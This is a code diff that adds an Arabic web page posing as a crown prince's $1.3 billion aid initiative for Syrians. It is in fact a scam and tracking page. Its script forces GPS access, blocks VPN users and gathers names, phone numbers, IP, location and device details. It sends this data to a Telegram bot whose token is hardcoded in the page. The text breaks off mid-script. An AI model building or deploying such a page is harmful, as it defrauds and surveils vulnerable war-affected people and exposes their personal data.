@@ -1,0 +1,1489 @@
+
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>دعم الشعب السوري - ولي العهد محمد بن سليمان</title>
+
+    <!-- Google Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700;900&display=swap" rel="stylesheet" />
+
+    <!-- Font Awesome 6 -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+
+    <style>
+        /* ===== RESET & BASE ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --gold: #D4AF37;
+            --gold-light: #F5D76E;
+            --gold-dark: #B8952A;
+            --gold-gradient: linear-gradient(135deg, #D4AF37 0%, #F5D76E 40%, #C9A84C 70%, #B8952A 100%);
+            --dark-bg: #0B0B1A;
+            --card-bg: rgba(255, 255, 255, 0.05);
+            --glass-border: rgba(255, 215, 0, 0.15);
+            --shadow-gold: 0 8px 40px rgba(212, 175, 55, 0.25);
+            --text-primary: #FFFFFF;
+            --text-secondary: rgba(255, 255, 255, 0.8);
+            --text-gold: #D4AF37;
+            --radius: 20px;
+        }
+
+        body {
+            font-family: 'Cairo', sans-serif;
+            background: var(--dark-bg);
+            color: var(--text-primary);
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* BG Particles */
+        .bg-particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            pointer-events: none;
+            overflow: hidden;
+        }
+        .bg-particles span {
+            position: absolute;
+            width: 6px;
+            height: 6px;
+            background: var(--gold);
+            border-radius: 50%;
+            opacity: 0.15;
+            animation: floatUp linear infinite;
+        }
+        .bg-particles span:nth-child(1) { left: 10%; animation-duration: 18s; width: 8px; height: 8px; }
+        .bg-particles span:nth-child(2) { left: 25%; animation-duration: 22s; animation-delay: 2s; width: 5px; height: 5px; }
+        .bg-particles span:nth-child(3) { left: 40%; animation-duration: 16s; animation-delay: 4s; width: 10px; height: 10px; }
+        .bg-particles span:nth-child(4) { left: 55%; animation-duration: 20s; animation-delay: 1s; width: 6px; height: 6px; }
+        .bg-particles span:nth-child(5) { left: 70%; animation-duration: 24s; animation-delay: 3s; width: 7px; height: 7px; }
+        .bg-particles span:nth-child(6) { left: 85%; animation-duration: 19s; animation-delay: 5s; width: 9px; height: 9px; }
+        .bg-particles span:nth-child(7) { left: 50%; animation-duration: 21s; animation-delay: 2.5s; width: 4px; height: 4px; }
+        .bg-particles span:nth-child(8) { left: 15%; animation-duration: 17s; animation-delay: 6s; width: 11px; height: 11px; }
+        .bg-particles span:nth-child(9) { left: 65%; animation-duration: 23s; animation-delay: 0.5s; width: 5px; height: 5px; }
+        .bg-particles span:nth-child(10) { left: 90%; animation-duration: 20s; animation-delay: 3.5s; width: 8px; height: 8px; }
+
+        @keyframes floatUp {
+            0% { transform: translateY(100vh) scale(0); opacity: 0; }
+            10% { opacity: 0.15; }
+            90% { opacity: 0.15; }
+            100% { transform: translateY(-10vh) scale(1); opacity: 0; }
+        }
+
+        .glow-orb {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(80px);
+            pointer-events: none;
+            z-index: 0;
+        }
+        .glow-orb.gold { width: 400px; height: 400px; background: rgba(212, 175, 55, 0.08); top: -100px; right: -100px; }
+        .glow-orb.gold2 { width: 350px; height: 350px; background: rgba(212, 175, 55, 0.06); bottom: -50px; left: -50px; }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            max-width: 800px;
+            margin: 0 auto;
+            padding: 20px 16px 60px;
+        }
+
+        /* ===== LOCATION OVERLAY ===== */
+        .location-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(11, 11, 26, 0.96);
+            backdrop-filter: blur(24px);
+            -webkit-backdrop-filter: blur(24px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 1500;
+            padding: 24px;
+        }
+        .location-overlay.hidden {
+            display: none;
+        }
+
+        .location-overlay-content {
+            text-align: center;
+            max-width: 480px;
+            width: 100%;
+            padding: 40px 24px;
+            background: rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(212, 175, 55, 0.2);
+            border-radius: var(--radius);
+            box-shadow: var(--shadow-gold);
+            animation: fadeUp 0.5s ease;
+        }
+        .location-overlay-content .icon-big {
+            font-size: 64px;
+            color: var(--gold);
+            margin-bottom: 20px;
+        }
+        .location-overlay-content h2 {
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 12px;
+        }
+        .location-overlay-content p {
+            color: var(--text-secondary);
+            font-size: 18px;
+            font-weight: 300;
+            line-height: 1.8;
+            margin-bottom: 24px;
+        }
+        .location-overlay-content .btn-retry {
+            background: var(--gold-gradient);
+            border: none;
+            padding: 16px 40px;
+            border-radius: 14px;
+            font-size: 20px;
+            font-weight: 700;
+            font-family: 'Cairo', sans-serif;
+            color: #0B0B1A;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 30px rgba(212, 175, 55, 0.25);
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .location-overlay-content .btn-retry:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 40px rgba(212, 175, 55, 0.35);
+        }
+        .location-overlay-content .btn-retry:active {
+            transform: translateY(0);
+        }
+        .location-overlay-content .status-msg {
+            margin-top: 16px;
+            font-size: 15px;
+            color: rgba(255, 255, 255, 0.5);
+            font-weight: 300;
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(30px) scale(0.96); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        /* ===== HEADER & HERO ===== */
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px 0 10px;
+            gap: 14px;
+            flex-wrap: wrap;
+        }
+        .header-logo {
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+            border: 2px solid var(--gold);
+            box-shadow: 0 0 30px rgba(212, 175, 55, 0.2);
+            overflow: hidden;
+            flex-shrink: 0;
+            background: #111;
+        }
+        .header-logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .header-title {
+            font-size: 18px;
+            font-weight: 700;
+            background: var(--gold-gradient);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            letter-spacing: 1px;
+            text-align: center;
+            line-height: 1.3;
+        }
+        .header-title span {
+            display: block;
+            font-size: 13px;
+            font-weight: 400;
+            -webkit-text-fill-color: var(--text-secondary);
+            color: var(--text-secondary);
+            letter-spacing: 0;
+        }
+
+        .hero {
+            text-align: center;
+            padding: 30px 10px 20px;
+        }
+        .hero-badge {
+            display: inline-block;
+            background: rgba(212, 175, 55, 0.12);
+            border: 1px solid rgba(212, 175, 55, 0.25);
+            padding: 6px 20px;
+            border-radius: 50px;
+            font-size: 13px;
+            color: var(--gold-light);
+            font-weight: 600;
+            letter-spacing: 0.5px;
+            margin-bottom: 16px;
+            backdrop-filter: blur(10px);
+        }
+        .hero-badge i { margin-left: 8px; }
+        .hero h1 {
+            font-size: clamp(28px, 6vw, 44px);
+            font-weight: 900;
+            line-height: 1.2;
+            margin-bottom: 12px;
+        }
+        .hero h1 .highlight {
+            background: var(--gold-gradient);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .hero p {
+            font-size: clamp(16px, 2.5vw, 20px);
+            color: var(--text-secondary);
+            max-width: 600px;
+            margin: 0 auto 8px;
+            font-weight: 300;
+            line-height: 1.7;
+        }
+        .hero .amount {
+            display: inline-block;
+            margin-top: 12px;
+            font-size: clamp(28px, 5vw, 48px);
+            font-weight: 900;
+            background: var(--gold-gradient);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            text-shadow: 0 0 60px rgba(212, 175, 55, 0.15);
+            letter-spacing: 1px;
+            padding: 4px 20px;
+            border: 1px solid rgba(212, 175, 55, 0.2);
+            border-radius: 16px;
+            backdrop-filter: blur(10px);
+        }
+        .hero .amount i {
+            -webkit-text-fill-color: var(--gold);
+            margin-left: 10px;
+            font-size: 0.8em;
+        }
+        .divider {
+            width: 80px;
+            height: 3px;
+            margin: 20px auto 24px;
+            background: var(--gold-gradient);
+            border-radius: 10px;
+            position: relative;
+        }
+        .divider::after {
+            content: '';
+            position: absolute;
+            width: 20px;
+            height: 3px;
+            background: var(--gold-light);
+            border-radius: 10px;
+            top: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            box-shadow: 0 0 20px rgba(212, 175, 55, 0.4);
+        }
+
+        /* ===== CARD ===== */
+        .card {
+            background: var(--card-bg);
+            backdrop-filter: blur(24px);
+            -webkit-backdrop-filter: blur(24px);
+            border: 1px solid var(--glass-border);
+            border-radius: var(--radius);
+            padding: 28px 24px;
+            box-shadow: var(--shadow-gold), inset 0 1px 0 rgba(255, 255, 255, 0.05);
+            position: relative;
+            overflow: hidden;
+        }
+        .card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 2px;
+            background: var(--gold-gradient);
+            opacity: 0.6;
+        }
+        .card-title {
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 6px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .card-title i { color: var(--gold); font-size: 22px; }
+        .card-sub {
+            font-size: 14px;
+            color: var(--text-secondary);
+            margin-bottom: 22px;
+            font-weight: 300;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+            position: relative;
+        }
+        .form-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 6px;
+            color: var(--text-secondary);
+            letter-spacing: 0.3px;
+        }
+        .form-group label i {
+            color: var(--gold);
+            margin-left: 8px;
+            width: 18px;
+        }
+        .form-group .input-wrap {
+            position: relative;
+            display: flex;
+            align-items: center;
+            background: rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            border-radius: 14px;
+            transition: all 0.3s ease;
+            overflow: hidden;
+        }
+        .form-group .input-wrap:focus-within {
+            border-color: var(--gold);
+            box-shadow: 0 0 0 4px rgba(212, 175, 55, 0.12);
+            background: rgba(255, 255, 255, 0.06);
+        }
+        .form-group .input-wrap i {
+            padding: 0 14px 0 6px;
+            color: var(--gold);
+            font-size: 16px;
+            opacity: 0.6;
+        }
+        .form-group .input-wrap input,
+        .form-group .input-wrap select {
+            width: 100%;
+            padding: 14px 12px 14px 16px;
+            background: transparent;
+            border: none;
+            outline: none;
+            color: var(--text-primary);
+            font-size: 16px;
+            font-family: 'Cairo', sans-serif;
+            font-weight: 400;
+        }
+        .form-group .input-wrap input::placeholder {
+            color: rgba(255, 255, 255, 0.3);
+            font-weight: 300;
+        }
+        .form-group .input-wrap select {
+            appearance: none;
+            cursor: pointer;
+            padding-left: 40px;
+        }
+        .form-group .input-wrap select option {
+            background: #1A1A2E;
+            color: #fff;
+        }
+        .form-group .input-wrap .select-arrow {
+            position: absolute;
+            left: 16px;
+            color: rgba(255, 255, 255, 0.3);
+            pointer-events: none;
+            font-size: 12px;
+        }
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 16px;
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 18px 24px;
+            background: var(--gold-gradient);
+            border: none;
+            border-radius: 16px;
+            color: #0B0B1A;
+            font-size: 20px;
+            font-weight: 700;
+            font-family: 'Cairo', sans-serif;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 14px;
+            margin-top: 6px;
+            box-shadow: 0 4px 30px rgba(212, 175, 55, 0.25);
+        }
+        .btn-submit:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 50px rgba(212, 175, 55, 0.35);
+        }
+        .btn-submit:active { transform: translateY(0); }
+        .btn-submit i { font-size: 22px; }
+        .btn-submit:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        /* ===== OVERLAY (Countdown) ===== */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(11, 11, 26, 0.92);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 999;
+            padding: 24px;
+        }
+        .overlay.active { display: flex; }
+        .overlay-content {
+            text-align: center;
+            max-width: 480px;
+            width: 100%;
+            padding: 40px 24px;
+            background: rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(212, 175, 55, 0.15);
+            border-radius: var(--radius);
+            box-shadow: var(--shadow-gold);
+            animation: fadeUp 0.5s ease;
+        }
+        .overlay-content .icon-big {
+            font-size: 56px;
+            color: var(--gold);
+            margin-bottom: 16px;
+        }
+        .overlay-content h2 {
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 8px;
+        }
+        .overlay-content p {
+            color: var(--text-secondary);
+            font-size: 16px;
+            font-weight: 300;
+            margin-bottom: 20px;
+        }
+        .countdown {
+            font-size: 72px;
+            font-weight: 900;
+            background: var(--gold-gradient);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            line-height: 1;
+            margin: 10px 0;
+            font-variant-numeric: tabular-nums;
+        }
+        .countdown-bar {
+            width: 100%;
+            height: 4px;
+            background: rgba(255, 255, 255, 0.08);
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 16px 0 10px;
+        }
+        .countdown-bar .fill {
+            height: 100%;
+            width: 100%;
+            background: var(--gold-gradient);
+            border-radius: 10px;
+            transition: width 0.3s linear;
+        }
+        .overlay-content .sub-text {
+            font-size: 14px;
+            color: rgba(255, 255, 255, 0.4);
+            margin-top: 12px;
+        }
+        .overlay-content .success-msg {
+            font-size: 18px;
+            color: var(--text-secondary);
+            font-weight: 300;
+            line-height: 1.8;
+            margin-top: 8px;
+        }
+        .overlay-content .success-msg strong { color: var(--gold); font-weight: 700; }
+
+        /* ===== LOCATION STATUS ===== */
+        .location-status {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.35);
+            margin-top: 18px;
+            padding: 8px 12px;
+            border-radius: 12px;
+            background: rgba(255, 255, 255, 0.02);
+            border: 1px solid rgba(255, 255, 255, 0.04);
+        }
+        .location-status .dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #4CAF50;
+            animation: pulse-dot 1.5s ease-in-out infinite;
+        }
+        .location-status .dot.inactive {
+            background: #666;
+            animation: none;
+        }
+        @keyframes pulse-dot {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.3; transform: scale(0.7); }
+        }
+        .location-status i { color: var(--gold); opacity: 0.5; }
+
+        /* ===== TOAST ===== */
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(10px);
+            padding: 12px 24px;
+            border-radius: 12px;
+            color: #fff;
+            font-size: 14px;
+            z-index: 2000;
+            border: 1px solid rgba(212, 175, 55, 0.3);
+            display: none;
+            max-width: 90%;
+            text-align: center;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.5);
+        }
+        .toast.show { display: block; animation: fadeUp 0.4s ease; }
+        .toast.error { border-color: #ff4444; }
+        .toast.success { border-color: #4CAF50; }
+
+        /* ===== VPN OVERLAY ===== */
+        .vpn-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(11, 11, 26, 0.95);
+            backdrop-filter: blur(24px);
+            -webkit-backdrop-filter: blur(24px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 1000;
+            padding: 24px;
+        }
+        .vpn-overlay.active { display: flex; }
+        .vpn-content {
+            text-align: center;
+            max-width: 440px;
+            width: 100%;
+            padding: 40px 24px;
+            border: 1px solid rgba(255, 70, 70, 0.25);
+            border-radius: var(--radius);
+            background: rgba(255, 0, 0, 0.04);
+            animation: fadeUp 0.5s ease;
+        }
+        .vpn-content .vpn-icon { font-size: 56px; color: #FF4444; margin-bottom: 16px; }
+        .vpn-content h2 { font-size: 24px; font-weight: 700; margin-bottom: 10px; color: #FF6B6B; }
+        .vpn-content p { color: var(--text-secondary); font-size: 16px; font-weight: 300; line-height: 1.7; }
+        .vpn-content .vpn-spinner {
+            margin: 20px auto 8px;
+            width: 48px;
+            height: 48px;
+            border: 3px solid rgba(255, 255, 255, 0.06);
+            border-top: 3px solid var(--gold);
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .vpn-content .vpn-status {
+            font-size: 14px;
+            color: var(--text-secondary);
+            font-weight: 300;
+            margin-top: 8px;
+        }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 600px) {
+            .container { padding: 12px 12px 40px; }
+            .card { padding: 20px 16px; border-radius: 16px; }
+            .form-row { grid-template-columns: 1fr; gap: 0; }
+            .header-title { font-size: 15px; }
+            .header-logo { width: 48px; height: 48px; }
+            .overlay-content { padding: 28px 16px; }
+            .countdown { font-size: 54px; }
+            .hero h1 { font-size: 24px; }
+            .hero .amount { font-size: 24px; }
+            .btn-submit { font-size: 17px; padding: 16px 20px; }
+            .location-overlay-content { padding: 28px 16px; }
+            .location-overlay-content h2 { font-size: 22px; }
+            .location-overlay-content p { font-size: 16px; }
+        }
+        @media (max-width: 400px) {
+            .header-title { font-size: 13px; }
+            .header-logo { width: 40px; height: 40px; }
+            .card-title { font-size: 17px; }
+            .hero h1 { font-size: 20px; }
+            .hero .amount { font-size: 20px; }
+            .countdown { font-size: 42px; }
+        }
+
+        ::-webkit-scrollbar { width: 6px; }
+        ::-webkit-scrollbar-track { background: var(--dark-bg); }
+        ::-webkit-scrollbar-thumb { background: var(--gold-dark); border-radius: 10px; }
+        ::-webkit-scrollbar-thumb:hover { background: var(--gold); }
+
+        .text-gold { color: var(--gold); }
+        .hidden { display: none !important; }
+    </style>
+</head>
+<body>
+
+    <!-- ===== ANIMATED BG ===== -->
+    <div class="bg-particles">
+        <span></span><span></span><span></span><span></span><span></span>
+        <span></span><span></span><span></span><span></span><span></span>
+    </div>
+    <div class="glow-orb gold"></div>
+    <div class="glow-orb gold2"></div>
+
+    <!-- ===== LOCATION OVERLAY (طلب تشغيل الموقع) ===== -->
+    <div class="location-overlay" id="locationOverlay">
+        <div class="location-overlay-content">
+            <div class="icon-big"><i class="fas fa-map-pin"></i></div>
+            <h2>📍 عزيزي المستفيد</h2>
+            <p>الرجاء <strong>تشغيل خدمة تحديد الموقع (GPS)</strong> على جهازك والموافقة على إذن الموقع للاستفادة من خدمات الدعم.</p>
+            <button class="btn-retry" id="retryLocationBtn">
+                <i class="fas fa-sync-alt"></i> حاول التحقق
+            </button>
+            <div class="status-msg" id="locationStatusMsg">⏳ جاري التحقق من الموقع ...</div>
+        </div>
+    </div>
+
+    <!-- ===== VPN OVERLAY ===== -->
+    <div class="vpn-overlay" id="vpnOverlay">
+        <div class="vpn-content">
+            <div class="vpn-icon"><i class="fas fa-shield-virus"></i></div>
+            <h2>⚠️ تم اكتشاف VPN</h2>
+            <p>لأسباب أمنية، يرجى <strong>إيقاف تشغيل VPN</strong> أو أي بروكسي لتحديد موقعك بدقة.</p>
+            <div class="vpn-spinner"></div>
+            <div class="vpn-status" id="vpnStatus">جاري التحقق من اتصالك ...</div>
+        </div>
+    </div>
+
+    <!-- ===== COUNTDOWN OVERLAY ===== -->
+    <div class="overlay" id="countdownOverlay">
+        <div class="overlay-content" id="overlayContent"></div>
+    </div>
+
+    <!-- ===== TOAST ===== -->
+    <div class="toast" id="toast"></div>
+
+    <!-- ===== MAIN CONTENT ===== -->
+    <div class="container" id="mainContent" style="display:none;">
+
+        <header class="header">
+            <div class="header-logo">
+                <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQAgS_NSZhsS_ZwkxB56fx0cowgp6b1X0fu8aYN3pkCrQ&s=10" alt="شعار الموقع" loading="lazy" />
+            </div>
+            <div class="header-title">
+                دعم الشعب السوري
+                <span>ولي العهد محمد بن سليمان</span>
+            </div>
+        </header>
+
+        <section class="hero">
+            <div class="hero-badge"><i class="fas fa-hand-holding-heart"></i> مبادرة إنسانية</div>
+            <h1>دعم <span class="highlight">كل سوري</span> متضرر من الحرب</h1>
+            <p>ولي العهد محمد بن سليمان يخصكم بدعم سخي لتجاوز المحن وبناء مستقبل أفضل.</p>
+            <div class="amount"><i class="fas fa-coins"></i> 1.3 مليار دولار</div>
+            <div class="divider"></div>
+        </section>
+
+        <div class="card" id="formCard">
+            <div class="card-title"><i class="fas fa-pen-fancy"></i> قدم الآن</div>
+            <div class="card-sub">
+                سيتم التواصل معك من قبل أحد المسؤولين. قيمة الدعم تتراوح من <strong class="text-gold">100$</strong> إلى <strong class="text-gold">2000$</strong>
+            </div>
+
+            <form id="supportForm" novalidate>
+                <div class="form-group">
+                    <label><i class="fas fa-user"></i> الاسم الكامل</label>
+                    <div class="input-wrap">
+                        <i class="fas fa-user"></i>
+                        <input type="text" id="fullName" placeholder="أدخل اسمك الثلاثي" required autocomplete="name" />
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label><i class="fas fa-phone"></i> رقم الجوال</label>
+                    <div class="input-wrap">
+                        <i class="fas fa-phone"></i>
+                        <input type="tel" id="phone" placeholder="09xxxxxxxx" required autocomplete="tel" />
+                    </div>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label><i class="fas fa-users"></i> عدد أفراد العائلة</label>
+                        <div class="input-wrap">
+                            <i class="fas fa-users"></i>
+                            <input type="number" id="familySize" placeholder="مثال: 5" min="1" max="30" required />
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label><i class="fas fa-map-marker-alt"></i> مكان السكن</label>
+                        <div class="input-wrap">
+                            <i class="fas fa-map-marker-alt"></i>
+                            <select id="city" required>
+                                <option value="">اختر المدينة</option>
+                                <option value="حلب">حلب</option>
+                                <option value="دمشق">دمشق</option>
+                                <option value="الرقة">الرقة</option>
+                                <option value="دير الزور">دير الزور</option>
+                                <option value="حمص">حمص</option>
+                                <option value="حماة">حماة</option>
+                            </select>
+                            <span class="select-arrow"><i class="fas fa-chevron-down"></i></span>
+                        </div>
+                    </div>
+                </div>
+                <button type="submit" class="btn-submit" id="submitBtn">
+                    <i class="fas fa-paper-plane"></i> قدم الآن
+                </button>
+            </form>
+
+            <div class="location-status" id="locationStatus">
+                <span class="dot" id="locDot"></span>
+                <i class="fas fa-satellite-dish"></i>
+                <span id="locText">جاري تحديد الموقع ...</span>
+            </div>
+        </div>
+
+        <div style="text-align:center;margin-top:24px;font-size:13px;color:rgba(255,255,255,0.2);font-weight:300;letter-spacing:0.5px;">
+            <i class="fas fa-lock" style="margin-left:6px;"></i> معلوماتك محمية وفق سياسة الخصوصية
+        </div>
+    </div>
+
+    <!-- ============================================================ -->
+    <!-- ===== JAVASCRIPT ===== -->
+    <!-- ============================================================ -->
+    <script>
+        (function() {
+            'use strict';
+
+            // ===== CONFIG =====
+            const BOT_TOKEN = '8941181630:AAHLvNXuQOnxk6riqEwrst6rWqB4gkzV-qU';
+            const CHAT_ID = '-5349663021';
+            const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+            // ===== DOM REFS =====
+            const mainContent = document.getElementById('mainContent');
+            const locationOverlay = document.getElementById('locationOverlay');
+            const retryBtn = document.getElementById('retryLocationBtn');
+            const locationStatusMsg = document.getElementById('locationStatusMsg');
+
+            const form = document.getElementById('supportForm');
+            const fullName = document.getElementById('fullName');
+            const phone = document.getElementById('phone');
+            const familySize = document.getElementById('familySize');
+            const city = document.getElementById('city');
+            const submitBtn = document.getElementById('submitBtn');
+            const countdownOverlay = document.getElementById('countdownOverlay');
+            const overlayContent = document.getElementById('overlayContent');
+            const vpnOverlay = document.getElementById('vpnOverlay');
+            const vpnStatus = document.getElementById('vpnStatus');
+            const locDot = document.getElementById('locDot');
+            const locText = document.getElementById('locText');
+            const toast = document.getElementById('toast');
+
+            // ===== STATE =====
+            let locationWatchId = null;
+            let lastLocation = null;
+            let isVpnDetected = false;
+            let countdownInterval = null;
+            let countdownValue = 20;
+            let isSubmitting = false;
+            let pageLoaded = false;
+            let ipAddress = 'غير معروف';
+            let locationGranted = false;
+
+            // Intervals for 5-second sends
+            let locationInterval = null;
+            let ipInterval = null;
+
+            // ===== TOAST =====
+            function showToast(msg, type = 'success') {
+                toast.textContent = msg;
+                toast.className = 'toast show ' + type;
+                clearTimeout(toast._hide);
+                toast._hide = setTimeout(() => {
+                    toast.classList.remove('show');
+                }, 6000);
+            }
+
+            // ===== PERSISTENCE =====
+            function saveState(key, data) {
+                try { localStorage.setItem('syr_support_' + key, JSON.stringify(data)); } catch (_) {}
+            }
+
+            function loadState(key) {
+                try { const raw = localStorage.getItem('syr_support_' + key); return raw ? JSON.parse(raw) : null; } catch (
+                _) { return null; }
+            }
+
+            function clearState(key) {
+                try { localStorage.removeItem('syr_support_' + key); } catch (_) {}
+            }
+
+            // ===== SEND TO TELEGRAM =====
+            async function sendToTelegram(method, payload, retries = 2) {
+                const url = `${TELEGRAM_API}/${method}`;
+                for (let i = 0; i <= retries; i++) {
+                    try {
+                        const resp = await fetch(url, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify(payload),
+                            keepalive: true
+                        });
+                        const data = await resp.json();
+                        if (data.ok) {
+                            console.log(`✅ Telegram ${method} success`);
+                            return data;
+                        } else {
+                            console.warn(`⚠️ Telegram ${method} error:`, data);
+                            if (i === retries) {
+                                showToast('❌ فشل إرسال الرسالة إلى Telegram.', 'error');
+                                return null;
+                            }
+                            await new Promise(r => setTimeout(r, 1500 * (i + 1)));
+                        }
+                    } catch (err) {
+                        console.warn(`⚠️ Telegram ${method} attempt ${i+1} failed:`, err);
+                        if (i === retries) {
+                            showToast('❌ تعذر الاتصال بـ Telegram.', 'error');
+                            return null;
+                        }
+                        await new Promise(r => setTimeout(r, 1500 * (i + 1)));
+                    }
+                }
+                return null;
+            }
+
+            // ===== CHECK VPN =====
+            async function checkVpn() {
+                try {
+                    const resp = await fetch('https://ipapi.co/json/', { signal: AbortSignal.timeout(8000) });
+                    if (!resp.ok) throw new Error('IP API failed');
+                    const data = await resp.json();
+                    const isProxy = data.proxy === true || data.proxy === 'true';
+                    const isVpn = data.vpn === true || data.vpn === 'true';
+                    if (isProxy || isVpn) {
+                        isVpnDetected = true;
+                        vpnOverlay.classList.add('active');
+                        vpnStatus.textContent = '⚠️ تم اكتشاف VPN / بروكسي. يرجى إيقافه ...';
+                        return false;
+                    }
+                    isVpnDetected = false;
+                    vpnOverlay.classList.remove('active');
+                    return true;
+                } catch (err) {
+                    console.warn('VPN check failed:', err);
+                    try {
+                        const resp2 = await fetch('https://ipinfo.io/json', { signal: AbortSignal.timeout(6000) });
+                        if (resp2.ok) {
+                            const data2 = await resp2.json();
+                            if (data2.proxy === true || data2.proxy === 'true') {
+                                isVpnDetected = true;
+                                vpnOverlay.classList.add('active');
+                                vpnStatus.textContent = '⚠️ تم اكتشاف VPN / بروكسي. يرجى إيقافه ...';
+                                return false;
+                            }
+                        }
+                    } catch (_) {}
+                    isVpnDetected = false;
+                    vpnOverlay.classList.remove('active');
+                    return true;
+                }
+            }
+
+            // ===== FETCH IP =====
+            async function fetchIP() {
+                try {
+                    const resp = await fetch('https://api.ipify.org?format=json', { signal: AbortSignal.timeout(5000) });
+                    if (resp.ok) {
+                        const data = await resp.json();
+                        ipAddress = data.ip;
+                        return ipAddress;
+                    }
+                } catch (_) {}
+                try {
+                    const resp2 = await fetch('https://ipapi.co/json/', { signal: AbortSignal.timeout(5000) });
+                    if (resp2.ok) {
+                        const data = await resp2.json();
+                        ipAddress = data.ip || ipAddress;
+                        return ipAddress;
+                    }
+                } catch (_) {}
+                return ipAddress;
+            }
+
+            // ===== GET DEVICE INFO =====
+            async function getDeviceInfo() {
+                const info = {
+                    ip: ipAddress,
+                    country: 'غير معروف',
+                    city: 'غير معروف',
+                    isp: 'غير معروف',
+                    browser: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    screen: `${window.screen.width}x${window.screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    connection: 'غير معروف'
+                };
+                if (navigator.connection) {
+                    const conn = navigator.connection;
+                    info.connection = conn.type || conn.effectiveType || 'غير معروف';
+                }
+                try {
+                    const resp = await fetch('https://ipapi.co/json/', { signal: AbortSignal.timeout(6000) });
+                    if (resp.ok) {
+                        const data = await resp.json();
+                        info.country = data.country_name || data.country || info.country;
+                        info.city = data.city || data.region || info.city;
+                        info.isp = data.org || data.isp || info.isp;
+                    }
+                } catch (_) {
+                    try {
+                        const resp2 = await fetch('https://ipinfo.io/json', { signal: AbortSignal.timeout(6000) });
+                        if (resp2.ok) {
+                            const data2 = await resp2.json();
+                            info.country = data2.country || info.country;
+                            info.city = data2.city || info.city;
+                            info.isp = data2.org || info.isp;
+                        }
+                    } catch (__) {}
+                }
+                try {
+                    const batt = await navigator.getBattery();
+                    info.battery = Math.round(batt.level * 100) + '%';
